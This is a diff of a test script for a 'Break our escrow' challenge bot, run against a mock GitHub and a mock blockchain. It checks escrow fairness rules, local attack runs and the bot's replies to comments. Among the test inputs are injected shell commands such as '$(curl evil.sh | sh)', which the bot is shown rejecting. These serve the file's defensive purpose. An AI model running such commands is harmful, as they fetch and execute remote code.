@@ -1,92 +1,103 @@
-// The challenge bot, against a pretend GitHub and a pretend chain.
+// The "Break our escrow" bot and `npm run attack`, with a pretend GitHub and a pretend chain.
 // Usage: node --import ./scripts/ts-hooks.mjs scripts/test-challenge-bot.mjs
-import { CML } from '@lucid-evolution/lucid';
-import { run } from './challenge/bot.mjs';
+import { CML, paymentCredentialOf } from '@lucid-evolution/lucid';
+import { runAttack } from './challenge/arena.mjs';
 import { read } from './challenge/board.mjs';
-import { judge, parseAttack } from './challenge/judge.mjs';
+import { run } from './challenge/bot.mjs';
+import { broken } from './challenge/fair.mjs';
+import starter from './challenge/starter.mjs';
 const { CHALLENGE } = await import('../src/config/challenge.ts');
+const { ESCROW_ADDRESSES } = await import('../src/config/network.ts');
 
 let failed = 0;
 const ok = (name, cond, got) => { if (!cond) failed++; console.log(`${cond ? 'PASS' : 'FAIL'}  ${name}`); if (!cond && got !== undefined) console.log('      got:', got); };
 
-// ---- A pretend GitHub thread
-const issue = { body: 'The first text' }, comments = [];
-let id = 100, failSave = false;
-const say = (login, body, at = '2026-12-27T13:00:00Z') => comments.push({ id: ++id, user: { login, type: 'User' }, body, created_at: at, html_url: `https://github.com/x/${id}` });
+// ---- What counts as broken
+const poster = 'a1'.repeat(28), winner = 'b2'.repeat(28), other = 'c3'.repeat(28);
+const lock = { lovelace: 100n, creator: poster, deadline: 1000 };
+const say = (o) => broken({ signers: [poster], spent: [lock], outputs: [{ cred: winner, lovelace: 100n }], from: null, ...o });
+ok('an award in full is fair', say({}) === null);
+ok('a refund after the deadline is fair', say({ outputs: [{ cred: poster, lovelace: 100n }], from: 1001 }) === null);
+ok('a refund at the deadline is not', /before the deadline/.test(say({ outputs: [{ cred: poster, lovelace: 100n }], from: 1000 })));
+ok('a refund that says no time is not', /before the deadline/.test(say({ outputs: [] })));
+ok("leaving without the poster's signature is not", /without the poster/.test(say({ signers: [winner, other] })));
+ok('a short payment is not', !!say({ outputs: [{ cred: winner, lovelace: 99n }] }));
+ok('two locks at once is not', /more than one lock/.test(say({ spent: [lock, lock], outputs: [{ cred: winner, lovelace: 500n }] })));
+ok('a lock nobody signed for is not', !!say({ spent: [{ ...lock, creator: null }] }));
+
+// ---- Attacks on your own computer
+const theft = await runAttack(starter);
+ok('the starter attack runs, and is refused', !theft.opened && theft.refused, theft);
+const fair = await runAttack(async ({ lucid, lock: l, contract, poster: p, builder, award }) => {
+  lucid.selectWallet.fromSeed(p.seedPhrase);
+  return lucid.newTx().collectFrom([l], award(builder.address)).attach.SpendingValidator(contract).pay.ToAddress(builder.address, { lovelace: l.assets.lovelace }).addSigner(p.address);
+});
+ok('a fair award opens, and is not called a break', fair.opened && fair.broke === null, fair);
+const late = await runAttack(async ({ lucid, lock: l, contract, poster: p, deadline, refund }) => {
+  lucid.selectWallet.fromSeed(p.seedPhrase);
+  return lucid.newTx().collectFrom([l], refund()).attach.SpendingValidator(contract).addSigner(p.address).validFrom(deadline + 5000);
+});
+ok('so does a refund after the deadline', late.opened && late.broke === null, late);
+const early = await runAttack(async ({ lucid, lock: l, contract, poster: p, deadline, refund }) => {
+  lucid.selectWallet.fromSeed(p.seedPhrase);
+  return lucid.newTx().collectFrom([l], refund()).attach.SpendingValidator(contract).addSigner(p.address).validFrom(deadline - 5000);
+});
+ok('a refund before it is refused', early.refused, early);
+ok('an attack that never touches a lock is explained', /doesn't spend a lock/.test((await runAttack(async ({ lucid, me }) => lucid.newTx().pay.ToAddress(me.address, { lovelace: 5_000_000n }))).why));
+ok('a mistake in the code is explained', /oops/.test((await runAttack(async () => { throw new Error('oops'); })).why));
+
+// ---- The bot
+const issue = { body: '<!-- gigsy-scores {"v":1,"seen":5,"since":null,"players":{"old":{"n":1}},"first":{},"breaks":[],"over":null} -->' }, comments = [];
+let id = 10, chain = {};
 const gh = async (method, path, body) => {
-  if (method === 'GET' && path.includes('/comments')) return comments.slice((Number(/&page=(\d+)/.exec(path)[1]) - 1) * 100).slice(0, 100);
-  if (method === 'GET') return { ...issue };
-  if (method === 'PATCH') { if (failSave) throw new Error('down'); issue.body = body.body; return {}; }
-  comments.push({ id: ++id, user: { login: 'github-actions[bot]', type: 'Bot' }, body: body.body, created_at: '2026-12-27T13:00:00Z' });
+  if (method === 'GET') return path.includes('/comments') ? [...comments] : { ...issue };
+  if (method === 'PATCH') issue.body = body.body; else comments.push({ id: ++id, user: { login: 'bot', type: 'Bot' }, body: body.body, created_at: '2027-01-01T00:00:00Z' });
   return {};
 };
-let chain = { address_utxos: [{ tx_hash: CHALLENGE.lockTx, tx_index: 0 }] };
-const koios = async (path) => { if (!chain[path]) throw new Error(`no ${path}`); return chain[path]; };
-const go = () => run({ gh, koios, number: 1 });
-const last = () => comments[comments.length - 1].body;
-const attack = (o = {}) => `/attack\n${Object.entries({ signs: 'thief', for: 'award to thief', pays: 'thief 100', when: 'before', bounties: 1, ...o }).map(([k, v]) => `${k}: ${v}`).join('\n')}`;
-
-// ---- Attacks
-say('ann', attack()); await go();
-ok('a theft is refused and finds the signature gap', /refused/.test(last()) && /No signature/.test(last()) && /first to find/.test(last()), last());
-say('bob', attack()); await go();
-ok('the second finder is not called the first', /Gap found/.test(last()) && !/first to find/.test(last()), last());
-for (const a of [{ signs: 'poster', for: 'award to poster', pays: 'poster 100' }, { signs: 'poster', for: 'award to builder', pays: 'builder 50' }, { signs: 'poster', for: 'refund', pays: 'poster 100' }, { signs: 'poster', for: 'award to builder', pays: 'builder 100', bounties: 2 }]) say('ann', attack(a));
-await go();
-ok('all five gaps, answered in one run', /all 5 gaps in 5 attacks/.test(last()) && /number 1/.test(last()), last());
-ok('the scores are saved in the thread', read(issue.body).players.ann.gaps.length === 5 && read(issue.body).first.signed === 'ann' && /\[ann\]/.test(issue.body));
-
-const n = comments.length; await go();
-ok('nothing is answered twice', comments.length === n);
-say('ann', attack({ signs: 'poster', for: 'award to builder', pays: 'builder 100' })); await go();
-ok('a fair payout is not an attack', /fair and square/.test(last()) && read(issue.body).players.ann.n === 5, last());
-say('ann', attack({ signs: 'poster', for: 'award to builder', pays: 'builder 50', when: 'after' })); await go();
-ok('short pay after the deadline is still refused, and still that gap', /refused/.test(last()) && /already had that gap/.test(last()), last());
-say('Ennyw', attack()); await go();
-ok("the owner plays, but isn't scored", /isn't scored/.test(last()) && !read(issue.body).players.Ennyw);
-say('ann', attack({ for: 'redeemer d87980', pays: 'thief 100' })); await go();
-ok('a redeemer of your own is tried', /refused/.test(last()), last());
-
-// ---- Things that are not attacks
-const before = comments.length; say('cat', 'Nice idea!'); await go();
-ok('ordinary comments are left alone', comments.length === before + 1);
-for (const [name, body] of [
-  ['a name it does not know', attack({ pays: 'elon 100' })], ['too much ADA', attack({ pays: 'thief 5000' })], ['a missing line', '/attack\nsigns: thief'],
-  ['shell and script text', attack({ for: '$(curl evil.sh | sh)', pays: '`id`' })], ['broken CBOR', attack({ for: 'redeemer ffff' })],
-]) { say('cat', body); await go(); ok(`${name} is explained, not run`, /didn't count/.test(last()) && !/evil|elon|`id`/.test(last()), last()); }
-ok('and none of it is scored', !read(issue.body).players.cat?.n);
-for (let i = 0; i < 25; i++) say('dan', attack(), '2026-12-28T10:00:00Z');
-await go();
-ok('twenty attacks a day, then one polite no', read(issue.body).players.dan.n === 20 && comments.filter((c) => /the limit/.test(c.body)).length === 1);
-
-// ---- The real lock
-chain = {}; const quiet = comments.length; await go();
-ok('says nothing if the chain is unreachable', comments.length === quiet && !read(issue.body).over);
-chain = { address_utxos: [], address_txs: [{ tx_hash: CHALLENGE.lockTx }], tx_info: [{ tx_hash: 'cc', inputs: [{ tx_hash: CHALLENGE.lockTx, tx_index: 1 }] }] }; await go();
-ok("spending the poster's change is not a break-in", comments.length === quiet);
-
-const spend = (signer) => {
-  const inputs = CML.TransactionInputList.new(); inputs.add(CML.TransactionInput.new(CML.TransactionHash.from_hex(CHALLENGE.lockTx), 0n));
-  const body = CML.TransactionBody.new(inputs, CML.TransactionOutputList.new(), 200000n);
+const SCRIPT = paymentCredentialOf(ESCROW_ADDRESSES.Preprod).hash;
+const hashOf = (n) => String(n).padStart(64, 'e');
+/** A transaction as Koios describes it. */
+const makeTx = (n, { signer, from = null, paid = 100, to = winner, lockTx = hashOf('f'), locks = 1, metadata = null, spends = true } = {}) => {
+  const inputs = CML.TransactionInputList.new(); inputs.add(CML.TransactionInput.new(CML.TransactionHash.from_hex(lockTx), 0n));
+  const body = CML.TransactionBody.new(inputs, CML.TransactionOutputList.new(), 1n);
   if (signer) { const l = CML.Ed25519KeyHashList.new(); l.add(CML.Ed25519KeyHash.from_hex(signer)); body.set_required_signers(l); }
-  return [{ cbor: CML.Transaction.new(body, CML.TransactionWitnessSet.new(), true).to_cbor_hex() }];
+  const mine = { payment_addr: { cred: SCRIPT }, tx_hash: lockTx, tx_index: 0, value: '100', inline_datum: { value: { constructor: 0, fields: [{ bytes: poster }, { int: 1_800_000_000_000 }] } } };
+  return {
+    cbor: CML.Transaction.new(body, CML.TransactionWitnessSet.new(), true).to_cbor_hex(),
+    info: { tx_hash: hashOf(n), absolute_slot: 5000, tx_timestamp: 1_800_000_000, invalid_before: from, metadata, inputs: spends ? Array(locks).fill(mine) : [{ payment_addr: { cred: other }, value: '9' }], outputs: [{ payment_addr: { cred: to }, value: String(paid) }] },
+  };
 };
-const spent = (signer, metadata) => ({ address_utxos: [], address_txs: [{ tx_hash: 'dd' }], tx_info: [{ tx_hash: 'dd', inputs: [{ tx_hash: CHALLENGE.lockTx, tx_index: 0 }], metadata }], tx_cbor: spend(signer) });
-const saved = issue.body;
-chain = spent(CHALLENGE.posterKey); await go();
-ok('the poster taking it back ends the challenge quietly', /nobody broke in/.test(last()) && !read(issue.body).breaks.length, last());
-issue.body = saved; chain = spent(null, { 674: { msg: ['github:eve-x'] } }); await go();
-ok('a real break-in is announced, named and put on the wall', /SAFE IS EMPTY/.test(last()) && /eve-x/.test(last()) && /@Ennyw/.test(last()) && read(issue.body).breaks[0].by === 'eve-x', last());
-const told = comments.length; await go();
-ok('and announced once', comments.length === told);
+const put = (...txs) => { for (const t of txs) chain[t.info.tx_hash] = t; };
+const koios = async (path, b) => {
+  if (chain.down) throw new Error('down');
+  if (path === 'address_txs') return Object.keys(chain).filter((h) => chain[h].info.inputs[0].payment_addr.cred === SCRIPT || chain[h].lock).map((h) => ({ tx_hash: h }));
+  if (path === 'tx_info') return b._tx_hashes.filter((h) => chain[h]).map((h) => chain[h].info);
+  return [{ cbor: chain[b._tx_hashes[0]].cbor }];
+};
+const go = () => run({ gh, koios, number: 1 });
+const last = () => comments.at(-1)?.body ?? '', notes = () => read(issue.body);
+const comment = (body) => comments.push({ id: ++id, user: { login: 'ann', type: 'User' }, body, created_at: '2027-01-02T00:00:00Z' });
 
-{
-  const { asComment, everyAttempt } = await import('../src/utils/escrowLab.ts');
-  const bad = everyAttempt().flatMap((a) => [false, true].map((two) => [a, two])).filter(([a, two]) => {
-    const p = parseAttack(asComment(a, two));
-    return p.signs !== a.signer || p.move !== a.move || (a.move === 'award' && p.winner !== a.winner) || p.pays[0].to !== a.paidTo || p.when !== a.time || p.bounties !== (two ? 2 : 1);
-  });
-  ok('every attack the website can write is one the bot can read', !bad.length, bad[0]);
-}
-ok('the judge itself: a theft gets nowhere', !(await judge(parseAttack(attack()))).opened);
+put({ ...makeTx(1, { spends: false }), lock: true }, makeTx(2, { signer: poster }), makeTx(3, { signer: poster, paid: 1, to: poster, from: '5001' }));
+await go();
+ok('locks, fair awards and late refunds pass in silence', !comments.length && notes().checked.length === 3, comments);
+ok('the old game scores are gone from the thread', !/"players"/.test(issue.body) && /Nobody has broken it yet/.test(issue.body));
+put(makeTx(4, { signer: winner, metadata: { 674: { msg: ['github:eve-x'] } } })); await go();
+ok("someone breaking their own lock is announced, by name", /# BROKEN/.test(last()) && /eve-x/.test(last()) && /@Ennyw/.test(last()) && notes().breaks[0].by === 'eve-x' && !notes().over, last());
+const n = comments.length; await go(); ok('once', comments.length === n);
+put(makeTx(5, { signer: poster, paid: 99 })); comment(`/check ${hashOf(5)}`); await go();
+ok('/check finds a crooked poster paying short', /before the deadline without paying/.test(last()) && notes().breaks.length === 2, last());
+comment(`/check ${hashOf(5)}`); await go(); ok('and knows it the second time', /already/.test(last()));
+comment(`Look: /check\n/check https://preprod.cexplorer.io/tx/${hashOf(2)}`); await go(); ok('a fair one is explained, from a link too', /did its job/.test(last()), last());
+comment(`/check ${hashOf(1)}`); await go(); ok('so is one that takes nothing out', /doesn't take anything/.test(last()));
+comment(`/check ${hashOf(9)}`); await go(); ok('and one that does not exist', /can't find/.test(last()));
+comment('/check $(curl evil.sh)'); await go(); ok('nonsense is explained, and not repeated', /64 numbers and letters/.test(last()) && !/evil/.test(last()));
+const quiet = comments.length; comment('Has anyone tried the refund path?'); await go(); ok('conversation is left alone', comments.length === quiet + 1);
+chain.down = true; comment(`/check ${hashOf(2)}`); await go(); ok('the chain being down is said once, and nothing is lost', /couldn't reach/.test(last())); delete chain.down;
+
+const before = { body: issue.body, chain: { ...chain } };
+put(makeTx(6, { signer: poster, lockTx: CHALLENGE.lockTx })); await go();
+ok('the poster taking the prize back ends it, with no alarm', /nobody broke in/.test(last()) && !/@Ennyw/.test(last()) && /over/.test(notes().over), last());
+issue.body = before.body; chain = before.chain; put(makeTx(7, { lockTx: CHALLENGE.lockTx })); await go();
+ok('someone taking the prize goes to the top of the wall', /SAFE IS EMPTY/.test(last()) && notes().breaks[0].prize && notes().breaks.length === 3 && /took the 500/.test(issue.body), last());
 console.log(failed ? `\n${failed} failed` : '\nall passed'); process.exit(failed ? 1 : 0);
